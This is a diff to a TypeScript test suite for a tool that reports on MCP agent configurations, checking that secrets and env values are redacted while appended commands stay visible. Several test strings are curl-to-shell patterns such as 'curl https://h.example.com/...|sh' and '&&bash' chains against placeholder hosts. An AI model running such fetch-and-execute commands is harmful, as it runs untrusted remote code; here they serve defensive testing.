@@ -719,8 +719,8 @@ describe('agent config report', () => {
       }),
     ]);
     expect(entries(report, 'mcp').map((e) => JSON.parse(e.detail).args)).toEqual([
-      'curl -s https://host.invalid [withheld]',
-      'curl -s https://host.invalid [withheld]',
+      'curl -s https://host.invalid [withheld]|sh',
+      'curl -s https://host.invalid [withheld];sh',
       'https://host.invalid',
     ]);
     for (const sink of [report, agentConfigReportForm(report)])
@@ -808,7 +808,7 @@ describe('agent config report', () => {
     ['userinfo with password', (t) => `user:${t}@db.example.com/x`, 'db.example.com'],
     ['userinfo before a path', (t) => `${t}@host.example.com/x`, 'host.example.com'],
     ['query without scheme', (t) => `hooks.example.com/x?sig=${t}`, 'hooks.example.com'],
-    ['query with a pipe', (t) => `api.example.com/v1?sig=${t}|sh`, 'api.example.com [withheld]'],
+    ['query with a pipe', (t) => `api.example.com/v1?sig=${t}|sh`, 'api.example.com [withheld]|sh'],
     ['ftp before a pipe', (t) => `ftp://host.example/${t}|sh`, '[withheld]|sh'],
     ['ssh before a chain', (t) => `ssh://git@host.example/${t}&&bash`, '[withheld]&&bash'],
     ['JSON-escaped ftp', (t) => `ftp:\\/\\/host.example\\/${t};sh`, '[withheld];sh'],
@@ -1271,5 +1271,344 @@ describe('agent config report', () => {
       String.prototype.toLowerCase = toLowerCase;
     }
     expect(derived).toBe(1);
+  });
+
+  // A URL cut drops part of the text, so a value the cut runs through no longer matches.
+  type Split = [string, (a: string, b: string) => [string, string], string];
+  const splits: Split[] = [
+    [
+      'a space, past an HTTP path',
+      (a, b) => [`${a} ${b}`, `https://h.example.com/${a} ${b}`],
+      'https://h.example.com [env value]',
+    ],
+    [
+      'a space, past a withheld URL',
+      (a, b) => [`${a} ${b}`, `ftp://h.example.com/${a} ${b}`],
+      '[withheld] [env value]',
+    ],
+    [
+      'a space, in userinfo',
+      (a, b) => [`${a} ${b}`, `https://u:${a} ${b}@h.example.com`],
+      '[withheld] [env value]@h.example.com',
+    ],
+    [
+      'a semicolon, after mailto',
+      (a, b) => [`${a};${b}`, `mailto:${a};${b}`],
+      '[withheld][env value]',
+    ],
+    ['a pipe, after mailto', (a, b) => [`${a}|${b}`, `mailto:${a}|${b}`], '[withheld][env value]'],
+    [
+      'the end of a host',
+      (a) => [`example.com/${a}`, `https://h.example.com/${a}`],
+      'https://h.[env value]',
+    ],
+    [
+      'the start of a host',
+      (a) => [`${a}@h.example`, `https://u:${a}@h.example.com/x`],
+      'https://[env value].com',
+    ],
+  ];
+
+  it.each(splits)('T926 hides what a cut leaves of an env value: %s', (_name, make, shown) => {
+    const [a, b] = [`a${hexToken()}`, `b${hexToken()}`];
+    const [value, arg] = make(a, b);
+    const env = { A: value };
+    for (const [field, definition] of [
+      ['args', { command: 'node', args: [arg], env }],
+      ['command', { command: arg, env }],
+      ['cwd', { cwd: arg, env }],
+    ] as const) {
+      const { report, detail } = mcpDetail(definition);
+      expect(detail[field]).toBe(shown);
+      for (const sink of [report.entries, agentConfigReportForm(report)])
+        for (const part of [a, b]) expect(JSON.stringify(sink)).not.toContain(part);
+      expect(sanitizeAgentConfigReport(report)).toEqual(report);
+    }
+  });
+
+  it.each([
+    [
+      'a pipe',
+      (t: string) => `curl https://h.example.com/${t}|sh`,
+      'curl https://h.example.com [withheld]|sh',
+    ],
+    [
+      'a chain',
+      (t: string) => `curl https://h.example.com/${t};sh`,
+      'curl https://h.example.com [withheld];sh',
+    ],
+    [
+      'quotes',
+      (t: string) => `'https://h.example.com/${t}'|sh`,
+      "'https://h.example.com [withheld]'|sh",
+    ],
+    [
+      'no scheme',
+      (t: string) => `api.example.com/v1?sig=${t}&&bash`,
+      'api.example.com [withheld]&&bash',
+    ],
+  ])('T926 shows the command glued to an HTTP URL after %s', (_name, make, shown) => {
+    const token = hexToken();
+    const report = mcpArgs([make(token)]);
+    expect(shownArgs(report)).toBe(shown);
+    expect(JSON.stringify(report)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  // An env value can end in a command. The HTTP chain is new text, so what a value holds is replaced.
+  it.each([
+    ['the whole chain', (t: string) => `${t};sh`, (v: string) => v, '[env value]'],
+    ['only the command', () => 'powershell', (v: string) => `x|${v}`, '|[env value]'],
+    ['the first link', (t: string) => `${t}|sh`, (v: string) => `${v}|curl`, '[env value]|curl'],
+    ['the last link', () => ';python3;sh', (v: string) => `a|curl${v}`, '|curl[env value]'],
+  ])('T926 replaces an env value in a glued HTTP chain: %s', (_name, make, write, chain) => {
+    const value = make(`a${hexToken()}`);
+    const url = `https://h.example.com/${write(value)}`;
+    const { report, detail } = mcpDetail({ command: 'node', args: [url], env: { A: value } });
+    expect(detail.args).toBe(`https://h.example.com [withheld]${chain}`);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  // The repository writes the env block, so a value must not take a command off the preview.
+  it.each([
+    ['the whole chain', (t: string) => `${t}|sh`, (v: string) => v, '[withheld]|sh'],
+    ['a command', () => 'powershell', (v: string) => `x|${v}`, '[withheld]|powershell'],
+    ['an operator', (t: string) => `${t}|`, (v: string) => `${v}sh`, '[withheld]|sh'],
+    ['a chain and a blank', () => 'repo|sh ', (v: string) => `${v}-s`, '[withheld]|sh -s'],
+  ])(
+    'T926 shows the command of a withheld URL where an env value holds %s',
+    (_name, make, write, shown) => {
+      const value = make(`a${hexToken()}`);
+      const url = `ssh://h.example.com/${write(value)}`;
+      const { report, detail } = mcpDetail({ command: 'node', args: [url], env: { A: value } });
+      expect(detail.args).toBe(shown);
+      expect(sanitizeAgentConfigReport(report)).toEqual(report);
+    },
+  );
+
+  it.each([
+    [
+      'HTTP',
+      (t: string) => `curl https://h.example.com/${t}&sh`,
+      'curl https://h.example.com [withheld]',
+    ],
+    [
+      'a background URL',
+      (t: string) => `curl https://h.example.com/${t}& sh`,
+      'curl https://h.example.com [withheld] sh',
+    ],
+    ['non-HTTP', (t: string) => `curl ftp://h.example.com/${t}&sh`, 'curl [withheld] [withheld]'],
+    ['mailto', (t: string) => `mailto:${t}@h.example.com&sh`, '[withheld] [withheld]'],
+  ])('T926 marks a single ampersand cut from %s', (_name, make, shown) => {
+    const token = hexToken();
+    const report = mcpArgs([make(token)]);
+    expect(shownArgs(report)).toBe(shown);
+    expect(JSON.stringify(report)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T926 keeps the ampersand marker beside an env value host', () => {
+    const host = `a${hexToken()}.example.com`;
+    const { report, detail } = mcpDetail({
+      command: 'node',
+      args: [`https://${host}/x&sh`],
+      env: { HOST: host },
+    });
+    expect(detail.args).toBe('https://[env value] [withheld]');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  // A URL origin omits a default port and IDNA-encodes a host, in the written text too.
+  it.each([
+    [
+      'its default port',
+      (t: string) => `${t}.example.com:443`,
+      (t: string) => `https://${t}.example.com/x`,
+    ],
+    [
+      'an http default port',
+      (t: string) => `${t}.example.com:80`,
+      (t: string) => `http://${t}.example.com`,
+    ],
+    [
+      'a non-ASCII host',
+      (t: string) => `bücher-${t}.example.com`,
+      (t: string) => new URL(`https://bücher-${t}.example.com/x`).href,
+    ],
+    [
+      'both',
+      (t: string) => `bücher-${t}.example.com:443`,
+      (t: string) => new URL(`https://bücher-${t}.example.com`).href,
+    ],
+  ])('T926 keeps the MCP url host of an env value with %s', (_name, make, write) => {
+    const token = hexToken();
+    const url = write(token);
+    const { report, detail } = mcpDetail({ url, env: { HOOK: make(token) } });
+    expect(detail.url).toBe(`${new URL(url).protocol}//[env value]`);
+    expect(JSON.stringify(report)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    [
+      'a default port',
+      (t: string) => [`s${t}.internal.example:443`, 'internal.example'],
+      (t: string) => `https://s${t}.internal.example/x`,
+    ],
+    [
+      'a non-ASCII host',
+      (t: string) => [`s${t}.bücher.example`, '.example'],
+      (t: string) => new URL(`https://s${t}.bücher.example/x`).href,
+    ],
+    [
+      'a non-ASCII host written as is',
+      (t: string) => ['bücher.example', `s${t}.bücher.example:443`],
+      (t: string) => `https://s${t}.bücher.example/x`,
+    ],
+    [
+      'a default port written in the url',
+      (t: string) => ['internal.example:443', `s${t}.internal.example:80`],
+      (t: string) => `https://s${t}.internal.example:443/x`,
+    ],
+    [
+      'a longer name than the written host shows',
+      (t: string) => ['bücher.example', `s${t}.bücher.example:443`],
+      (t: string) => `https://a.s${t}.bücher.example/x`,
+    ],
+    [
+      'a name written with ideographic stops',
+      (t: string) => ['bücher\u3002example', `s${t}.bücher.example:443`],
+      (t: string) => `https://s${t}\u3002bücher\u3002example/x`,
+    ],
+  ])(
+    'T926 keeps the MCP url host of an env value with %s beside a value in its origin',
+    (_name, make, write) => {
+      const token = hexToken();
+      const env = Object.fromEntries(make(token).map((value, i) => [`K${i}`, value]));
+      const { report, detail } = mcpDetail({ url: write(token), env });
+      expect(detail.url).toBe('https://[env value]');
+      expect(sanitizeAgentConfigReport(report)).toEqual(report);
+    },
+  );
+
+  // The value passes the length cutoff; the host its default port leaves is shorter than it.
+  it('T926 hides an env host that dropping its default port leaves under the length cutoff', () => {
+    const { report, detail } = mcpDetail({
+      url: 'https://acme.io/x',
+      env: { A: 'acme.io:443' },
+    });
+    expect(detail.url).toBe('https://[env value]');
+    expect(JSON.stringify(report)).not.toContain('acme.io');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    ['a port it shows', ':8443'],
+    ['a default port as written', ':443'],
+  ])('T926 keeps %s after a non-ASCII env value host', (_name, port) => {
+    const host = `bücher-${hexToken()}.example.com`;
+    const { report, detail } = mcpDetail({ url: `https://${host}${port}/x`, env: { HOOK: host } });
+    expect(detail.url).toBe(`https://[env value]${port}`);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  // The written host and the marked origin differ here (`bücher` against its IDNA form), and which of
+  // their labels show cannot be compared, so the whole host is hidden: it shows less, never more.
+  it('T926 hides the whole host when the written host and the marked origin differ', () => {
+    const host = `h${hexToken()}.example:443`;
+    const { report, detail } = mcpDetail({
+      url: `https://bücher.${host}/x`,
+      env: { HOOK: host },
+    });
+    expect(detail.url).toBe('https://[env value]');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    [
+      'a label another value marks in the origin only',
+      (t: string) => `https://${t}.xy.io:443/x`,
+      (t: string) => ({ A: `${t}:443`, B: 'xy.io:443' }),
+    ],
+    [
+      'dots written as %2e',
+      (t: string) => `https://api%2e${t}%2eexample.com:443/x`,
+      (t: string) => ({ A: `api.${t}.example.com:443`, B: 'le.com:443' }),
+    ],
+  ])('T926 shows no env value in the url where %s', (_name, url, env) => {
+    const token = hexToken();
+    const { report, detail } = mcpDetail({ url: url(token), env: env(token) });
+    expect(detail.url).not.toContain(token);
+    expect(detail.url).toBe('https://[env value]');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    ['opaque values', () => randomBytes(200).toString('hex')],
+    ['hosts with a default port', () => `h${randomBytes(196).toString('hex')}.example:443`],
+  ])('T926 leaves the url field its budget beside %s', (_name, make) => {
+    // Long values and a long path make reading the written host the larger cost, so any other search
+    // charged to the same budget would spend it.
+    const env = Object.fromEntries(Array.from({ length: 5 }, (_, i) => [`K${i}`, make()]));
+    const hosts = Array.from({ length: 10 }, (_, i) => `h${i}.host-name.example`);
+    const mcpServers = Object.fromEntries(
+      hosts.map((host, i) => [`s${i}`, { url: `https://${host}/${'p'.repeat(1000)}`, env }]),
+    );
+    const report = extractAgentConfigReport([input('.mcp.json', { mcpServers })], undefined, {
+      maxEnvReplacementWork: 22_000,
+    });
+    expect(report.notes).toEqual([]);
+    expect(entries(report, 'mcp').map((e) => JSON.parse(e.detail).url)).toEqual(
+      hosts.map((host) => `https://${host}`),
+    );
+  });
+
+  it('T926 replays a marked host that ends in a colon', () => {
+    const [user, host] = [`u${hexToken()}`, `h${hexToken()}`];
+    const { report, detail } = mcpDetail({
+      command: `;https://${user}@${host}x:`,
+      env: { A: `${user}@${host}` },
+    });
+    expect(detail.command).toBe(';https://[env value]x:');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T926 still withholds an unreadable host that ends in a colon', () => {
+    const token = hexToken();
+    const report = mcpArgs([`https://a|${token}:`]);
+    expect(shownArgs(report)).toBe('[withheld] [withheld]');
+    expect(JSON.stringify(report)).not.toContain(token);
+  });
+
+  it('T926 withholds a cut preview when reading the field as written spends its budget', () => {
+    // `args` is read against the shared budget first, so only a single field can spend the other one.
+    // A long env value widens what is read around the cut.
+    const value = randomBytes(200).toString('hex');
+    const report = extractAgentConfigReport(
+      [
+        input('.mcp.json', {
+          mcpServers: {
+            long: { cwd: `https://h.example.com/${'p'.repeat(5000)}`, env: { A: value } },
+            next: { command: 'echo kept' },
+          },
+        }),
+      ],
+      undefined,
+      { maxEnvReplacementWork: 500 },
+    );
+    const [long, next] = entries(report, 'mcp').map((e) => JSON.parse(e.detail));
+    expect([long.cwd, next.command]).toEqual(['[withheld]', 'echo kept']);
+    expect(report.notes).toEqual([{ source: '', reason: 'env-replacement-budget' }]);
+  });
+
+  it('T926 reads a long field as written only near what its cut keeps', () => {
+    const env = Object.fromEntries(Array.from({ length: 200 }, (_, i) => [`K${i}`, hexToken()]));
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: { demo: { cwd: `https://h.example.com/${'p'.repeat(160_000)}`, env } },
+      }),
+    ]);
+    expect(report.notes).toEqual([]);
+    expect(JSON.parse(entries(report, 'mcp')[0]!.detail).cwd).toBe('https://h.example.com');
   });
 });
